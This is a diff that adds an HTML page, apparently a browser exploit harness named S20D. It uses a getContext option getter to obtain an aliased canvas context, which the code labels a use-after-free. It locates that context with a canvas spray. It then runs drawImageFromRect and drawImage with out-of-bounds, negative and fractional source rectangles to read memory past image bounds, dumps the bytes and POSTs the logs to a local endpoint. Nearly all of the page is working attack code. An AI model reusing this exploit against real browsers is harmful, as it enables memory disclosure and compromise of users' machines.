@@ -1,0 +1,243 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S20D</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+
+function setup(){
+  var canvas=document.createElement("canvas");
+  canvas.width=32;canvas.height=32;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx) return null;
+  var sprayCtxs=[];var sprayCanvases=[];
+  for(var i=0;i<10;i++){
+    var c=document.createElement("canvas");c.width=32;c.height=32;
+    var ctx=c.getContext("2d");ctx.lineWidth=5500+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+  var lw=dCtx.lineWidth;
+  if(lw<5500||lw>=5510) return null;
+  var idx=lw-5500;
+  return {dCtx:dCtx,vCtx:sprayCtxs[idx],vCanvas:sprayCanvases[idx]};
+}
+
+function loadImg(src,cb){
+  var img=new Image();
+  img.onload=function(){cb(img);};
+  img.onerror=function(){cb(null);};
+  img.src=src;
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S20D: drawImageFromRect HTMLImageElement OOB ===");
+
+var uaf=setup();
+if(!uaf){L("FAIL: no alias");return;}
+L("alias OK");
+
+// 1x1 red PNG as data URL (smallest possible image)
+var tiny1x1="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8/5+hHgAHggJ/PchI7wAAAABJRU5ErkJggg==";
+
+// 2x2 PNG
+var tiny2x2="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAIAAAACCAYAAABytg0kAAAAEklEQVR42mP8/5+hnoEIwMgAABzeBQhMNrKZAAAAAElFTkSuQmCC";
+
+loadImg(tiny1x1, function(img1){
+  if(!img1){L("FAIL: 1x1 img");return;}
+  L("1x1 img loaded: "+img1.naturalWidth+"x"+img1.naturalHeight);
+
+  // === T1: drawImageFromRect baseline (normal rect) ===
+  L("--- T1: baseline ---");
+  try{
+    uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+    uaf.dCtx.drawImageFromRect(img1, 0,0,1,1, 0,0,8,8, "source-over");
+    var id=uaf.dCtx.getImageData(0,0,8,1);
+    L("T1: normal [0]=rgba("+id.data[0]+","+id.data[1]+","+id.data[2]+","+id.data[3]+")");
+  }catch(e){L("T1: "+e.message);}
+
+  // === T2: OOB — read past 1x1 image bounds ===
+  L("--- T2: OOB right/down from 1x1 ---");
+  try{
+    uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+    // Source rect 0,0,32,32 from 1x1 image — reads 31x31 pixels OOB
+    uaf.dCtx.drawImageFromRect(img1, 0,0,32,32, 0,0,32,32, "source-over");
+    var id=uaf.dCtx.getImageData(0,0,32,32);
+
+    var nonblack=0;var dump=[];
+    for(var y=0;y<32;y++){
+      for(var x=0;x<32;x++){
+        var off=(y*32+x)*4;
+        var r=id.data[off],g=id.data[off+1],b=id.data[off+2],a=id.data[off+3];
+        if(r!==0||g!==0||b!==0){
+          nonblack++;
+          if(nonblack<=20) dump.push("["+x+","+y+"]="+r+","+g+","+b+","+a);
+        }
+      }
+    }
+    L("T2: nonblack="+nonblack+"/1024");
+    for(var i=0;i<dump.length;i++) L("T2: "+dump[i]);
+  }catch(e){L("T2: "+e.message);}
+
+  // === T3: OOB — negative source coords ===
+  L("--- T3: negative source coords ---");
+  try{
+    uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+    uaf.dCtx.drawImageFromRect(img1, -16,-16,32,32, 0,0,32,32, "source-over");
+    var id=uaf.dCtx.getImageData(0,0,32,32);
+
+    var nonblack=0;var dump=[];
+    for(var y=0;y<32;y++){
+      for(var x=0;x<32;x++){
+        var off=(y*32+x)*4;
+        var r=id.data[off],g=id.data[off+1],b=id.data[off+2],a=id.data[off+3];
+        if(r!==0||g!==0||b!==0){
+          nonblack++;
+          if(nonblack<=20) dump.push("["+x+","+y+"]="+r+","+g+","+b+","+a);
+        }
+      }
+    }
+    L("T3: nonblack="+nonblack+"/1024");
+    for(var i=0;i<dump.length;i++) L("T3: "+dump[i]);
+  }catch(e){L("T3: "+e.message);}
+
+  // === T4: OOB — large negative ===
+  L("--- T4: large negative (-1000) ---");
+  try{
+    uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+    uaf.dCtx.drawImageFromRect(img1, -1000,-1000,2000,2000, 0,0,32,32, "source-over");
+    var id=uaf.dCtx.getImageData(0,0,32,32);
+
+    var nonblack=0;
+    for(var y=0;y<32;y++){
+      for(var x=0;x<32;x++){
+        var off=(y*32+x)*4;
+        if(id.data[off]!==0||id.data[off+1]!==0||id.data[off+2]!==0) nonblack++;
+      }
+    }
+    L("T4: nonblack="+nonblack+"/1024");
+  }catch(e){L("T4: "+e.message);}
+
+  // === T5: Use crafted/valid.png (64x64) ===
+  loadImg("/crafted/valid.png", function(img64){
+    if(!img64){L("T5: no img");testT6(uaf);return;}
+    L("--- T5: drawImageFromRect from 64x64 OOB ---");
+    try{
+      uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+      // Read from x=60..92 (32 pixels past right edge)
+      uaf.dCtx.drawImageFromRect(img64, 60,0,32,32, 0,0,32,32, "source-over");
+      var id=uaf.dCtx.getImageData(0,0,32,1);
+
+      var dump="";
+      for(var x=0;x<32;x++){
+        var off=x*4;
+        dump+=hexbyte(id.data[off])+hexbyte(id.data[off+1])+hexbyte(id.data[off+2])+hexbyte(id.data[off+3])+" ";
+      }
+      L("T5: row0 (x=60..91): "+dump);
+
+      // Count how many pixels are from image vs OOB
+      var fromImg=0;var oob=0;
+      for(var x=0;x<32;x++){
+        var off=x*4;
+        if(x<4){
+          // x=60..63 should be from image
+          if(id.data[off+3]>0) fromImg++;
+        }else{
+          // x=64..91 should be OOB
+          if(id.data[off]!==0||id.data[off+1]!==0||id.data[off+2]!==0||id.data[off+3]!==0) oob++;
+        }
+      }
+      L("T5: fromImg="+fromImg+" OOB nonzero="+oob);
+
+      if(oob>0) L("T5: *** OOB DATA DETECTED! ***");
+    }catch(e){L("T5: "+e.message);}
+
+    // === T5b: Read bottom edge ===
+    L("--- T5b: bottom edge OOB ---");
+    try{
+      uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+      uaf.dCtx.drawImageFromRect(img64, 0,60,32,32, 0,0,32,32, "source-over");
+      var id=uaf.dCtx.getImageData(0,0,1,32);
+      var oob=0;
+      for(var y=4;y<32;y++){
+        var off=y*4;
+        if(id.data[off]!==0||id.data[off+1]!==0||id.data[off+2]!==0||id.data[off+3]!==0) oob++;
+      }
+      L("T5b: bottom OOB nonzero="+oob);
+    }catch(e){L("T5b: "+e.message);}
+
+    testT6(uaf);
+  });
+});
+}
+
+function testT6(uaf){
+  // === T6: drawImageFromRect with float coords ===
+  L("--- T6: float source coords ---");
+  loadImg("/crafted/valid.png", function(img){
+    if(!img){L("T6: no img");testT7(uaf);return;}
+    try{
+      uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+      // Float coords might bypass integer clipping
+      uaf.dCtx.drawImageFromRect(img, 63.9,63.9, 0.2,0.2, 0,0,32,32, "source-over");
+      var id=uaf.dCtx.getImageData(0,0,4,1);
+      L("T6: float px[0]=rgba("+id.data[0]+","+id.data[1]+","+id.data[2]+","+id.data[3]+")");
+
+      // Very small source rect past boundary
+      uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+      uaf.dCtx.drawImageFromRect(img, 64.1,0, 1,1, 0,0,8,8, "source-over");
+      var id2=uaf.dCtx.getImageData(0,0,4,1);
+      L("T6b: past-edge px[0]=rgba("+id2.data[0]+","+id2.data[1]+","+id2.data[2]+","+id2.data[3]+")");
+    }catch(e){L("T6: "+e.message);}
+    testT7(uaf);
+  });
+}
+
+function testT7(uaf){
+  // === T7: drawImage (standard) with HTMLImageElement OOB ===
+  L("--- T7: standard drawImage OOB with <img> ---");
+  loadImg("/crafted/valid.png", function(img){
+    if(!img){L("T7: no img");finish();return;}
+    try{
+      uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+      // 9-arg drawImage with OOB source rect
+      uaf.dCtx.drawImage(img, 60,60,32,32, 0,0,32,32);
+      var id=uaf.dCtx.getImageData(0,0,32,1);
+      var oob=0;
+      for(var x=4;x<32;x++){
+        var off=x*4;
+        if(id.data[off]!==0||id.data[off+1]!==0||id.data[off+2]!==0||id.data[off+3]!==0) oob++;
+      }
+      L("T7: standard drawImage OOB nonzero="+oob);
+
+      // Also try negative
+      uaf.vCtx.fillStyle="#000000";uaf.vCtx.fillRect(0,0,32,32);
+      uaf.dCtx.drawImage(img, -10,-10,32,32, 0,0,32,32);
+      var id2=uaf.dCtx.getImageData(0,0,32,1);
+      var dump="";
+      for(var x=0;x<8;x++){
+        var off=x*4;
+        dump+=hexbyte(id2.data[off])+hexbyte(id2.data[off+1])+hexbyte(id2.data[off+2])+" ";
+      }
+      L("T7b: neg drawImage: "+dump);
+    }catch(e){L("T7: "+e.message);}
+    finish();
+  });
+}
+
+function finish(){
+  L("=== S20D DONE ===");
+}
+</script>
+</body>
+</html>
